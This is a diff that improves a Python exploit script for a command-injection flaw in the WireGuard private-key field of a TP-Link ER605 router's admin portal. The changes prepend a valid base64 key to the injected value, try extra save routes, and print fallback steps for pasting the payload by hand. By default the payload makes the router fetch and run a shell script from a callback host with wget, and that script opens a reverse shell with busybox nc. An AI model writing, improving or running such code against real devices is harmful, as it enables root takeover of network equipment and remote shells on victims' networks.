@@ -3,16 +3,23 @@
 
 Facts: post-auth Omada portal, WireGuard private-key field, root RCE (CVSS 9.3 AV:A).
 Fixed ER605 2.3.1 Build 20251015 Rel.78291. No public PoC: endpoints vary by build.
+Endpoint paths below are lab-verify candidates; every response is printed for manual fallback.
+
+The injected value starts with a syntactically valid 32-byte base64 WireGuard key
+(generated per run, or --key-prefix) so the interface parser keeps a usable key,
+then appends `;payload;`. Some builds need an explicit Save/Apply after the set
+request; --apply also posts the candidate save routes (and says so if none answer).
 
 Usage (lab-confirm the schema first; see --list):
   python3 05_cve_2025_7850.py --base https://192.168.0.1 --user admin --pass admin \
       --callback-ip 10.13.37.20 --listen --apply
-  # then open the VPN page and save if --apply misses; payload is printed for paste.
+  # if no callback: open the VPN page and press Save, or paste the printed payload.
 
 The default payload fetches http://<callback>/p.sh. Listener serves it and logs hits.
 Exit codes: 0 request sent, 2 login failed, 3 no candidate accepted (paste manually).
 """
-import argparse, http.cookiejar, re, ssl, sys, threading, time, urllib.parse, urllib.request
+import argparse, base64, http.cookiejar, os, re, ssl, sys, threading, time
+import urllib.error, urllib.parse, urllib.request
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
 UA = "Mozilla/5.0 (X11; Linux x86_64) er605-7850/1.0"
@@ -21,6 +28,7 @@ PAGES = ["/admin/vpn/wireguard", "/admin/network/wireguard", "/admin/vpn/wiregua
          "/admin/network/wireguard/config"]
 SETS = ["/admin/vpn/wireguard/set", "/admin/vpn/wireguard/config/set",
         "/admin/network/wireguard/set", "/admin/network/wireguard/config/set"]
+SAVES = ["/admin/vpn/wireguard/save", "/admin/network/wireguard/save"]
 SCRIPT = """#!/bin/sh
 (id; uname -a; cat /proc/cmdline) > /tmp/.s 2>/dev/null
 (busybox nc {ip} {port} -e /bin/sh &) 2>/dev/null || \
@@ -142,6 +150,32 @@ def do_apply(s, payload):
     return accepted
 
 
+def make_key_prefix(supplied: str) -> str:
+    """Return a 44-char base64 WireGuard key (generated) or the validated user value."""
+    if not supplied:
+        return base64.b64encode(os.urandom(32)).decode()
+    try:
+        raw = base64.b64decode(supplied, validate=True)
+        if len(raw) != 32:
+            print(f"[!] --key-prefix decodes to {len(raw)} bytes; WireGuard keys are 32")
+    except Exception as e:
+        print(f"[!] --key-prefix is not valid base64 ({e}); using it verbatim")
+    return supplied
+
+
+def do_save(s):
+    """Some builds persist only on an explicit save/commit route; try the likely ones."""
+    print("[*] candidate save/commit routes:")
+    for path in SAVES:
+        for form in ({"action": "save"}, {}):
+            try:
+                st, final, body = s.post(path, form)
+            except Exception as e:
+                print(f"  [{path}] ERR {e}")
+                continue
+            print(f"  [{path}] save {st} body={body[:80]!r}")
+
+
 def listener():
     srv = ThreadingHTTPServer(("0.0.0.0", ARGS.listen_port), Listener)
     print(f"[*] listener http://0.0.0.0:{ARGS.listen_port}/p.sh")
@@ -158,12 +192,16 @@ def main():
     ap.add_argument("--callback-ip", required=True)
     ap.add_argument("--listen-port", type=int, default=8000)
     ap.add_argument("--payload", default="")
+    ap.add_argument("--key-prefix", default="",
+                    help="valid base64 32-byte key to precede the payload (default: random)")
     ap.add_argument("--list", action="store_true")
     ap.add_argument("--apply", action="store_true")
     ap.add_argument("--listen", action="store_true")
     ARGS = ap.parse_args()
+    ARGS.key_prefix = make_key_prefix(ARGS.key_prefix)
     if not ARGS.payload:
-        ARGS.payload = f"KEY;wget -qO- http://{ARGS.callback_ip}:{ARGS.listen_port}/p.sh|sh;"
+        ARGS.payload = (f"{ARGS.key_prefix};"
+                        f"wget -qO- http://{ARGS.callback_ip}:{ARGS.listen_port}/p.sh|sh;")
     print(f"[*] injected key: {ARGS.payload}")
     if ARGS.listen:
         listener()
@@ -175,7 +213,11 @@ def main():
         do_list(s)
     if ARGS.apply:
         ok = do_apply(s, ARGS.payload)
+        if ok:
+            do_save(s)
         print(f"[*] apply requests sent={'yes' if ok else 'no'}; watch the listener/callback")
+        print("[*] if the callback is silent, open the VPN page and press Save/Apply, "
+              "or paste the printed payload by hand")
         if not ok:
             sys.exit(3)
     if ARGS.listen:
@@ -190,4 +232,3 @@ def main():
 if __name__ == "__main__":
     main()
 
-        return False
